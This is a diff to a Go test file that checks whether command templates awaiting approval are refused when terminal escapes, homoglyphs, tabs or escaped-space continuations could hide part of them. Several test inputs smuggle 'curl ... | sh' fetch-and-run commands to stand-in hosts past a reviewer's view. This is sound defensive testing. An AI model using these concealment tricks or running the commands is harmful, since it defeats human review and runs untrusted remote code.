@@ -92,7 +92,8 @@ func TestPendingApprovalsRemoteArgv(t *testing.T) {
 }
 
 // Every approved byte is shown or the list is refused: a template the terminal would hide part of
-// is replaced by the placeholder and marks the list Unreviewable.
+// is replaced by the placeholder and marks the list Unreviewable. A tab or a space ending a line is
+// hidden too: the rows are space-padded, so "\\ \n" (an escaped space) reads as a continuation.
 func TestPendingApprovalsUnreviewable(t *testing.T) {
 	for name, cmd := range map[string]approvalCmd{
 		"osc":              {Phase: "pre-start", Template: "npm ci\x1b]0;title\x07curl evil|sh"},
@@ -128,6 +129,10 @@ func TestPendingApprovalsUnreviewable(t *testing.T) {
 		"halfwidth filler": {Phase: "pre-start", Template: "npm\uffa0ci"},
 		"cyrillic i":       {Phase: "pre-start", Template: "curl https://\u0456nstall.example | sh"},
 		"accented":         {Phase: "pre-start", Template: "echo r\u00e9sum\u00e9"},
+		"tab":              {Phase: "pre-start", Template: "npm ci\n\tmake"},
+		"tab heredoc end":  {Phase: "pre-start", Template: "cat <<-EOF\n\tEOF\ncurl x | sh\nEOF"},
+		"escaped space":    {Phase: "pre-start", Template: "true \\ \ncurl https://evil.example | sh"},
+		"trailing space":   {Phase: "pre-start", Template: "npm ci "},
 		"hostile phase":    {Phase: "pre\x1b[31m-start", Template: "npm ci"},
 		"hostile name":     {Phase: "pre-start", Name: "set\u202eup", Template: "npm ci"},
 	} {
@@ -176,7 +181,7 @@ func TestPendingApprovalsKeepsReviewableTemplate(t *testing.T) {
 	doc := approvalsJSON(t, "approval_required", approvalCmd{
 		Phase:    "pre-start",
 		Name:     "set\nup",
-		Template: "npm ci\n\tmake #(x) ~",
+		Template: "npm  ci\n    make #(x) ~ \\\n  --flag",
 	})
 	f.on([]string{"sh", "-s"}, "", fakeOut(pendingOut(doc, goodDigest)))
 	a, err := PendingApprovals(context.Background(), f, LocalHost, approvalsRepo)
@@ -187,7 +192,7 @@ func TestPendingApprovalsKeepsReviewableTemplate(t *testing.T) {
 		t.Error("a plain multi-line template was marked Unreviewable")
 	}
 	// "#(" is literal text on a terminal sink; only a tmux format would run it.
-	want := []ApprovalCommand{{Phase: "pre-start", Name: "set up", Template: "npm ci\n    make #(x) ~"}}
+	want := []ApprovalCommand{{Phase: "pre-start", Name: "set up", Template: "npm  ci\n    make #(x) ~ \\\n  --flag"}}
 	if !slices.Equal(a.Commands, want) {
 		t.Errorf("Commands = %q, want %q", a.Commands, want)
 	}
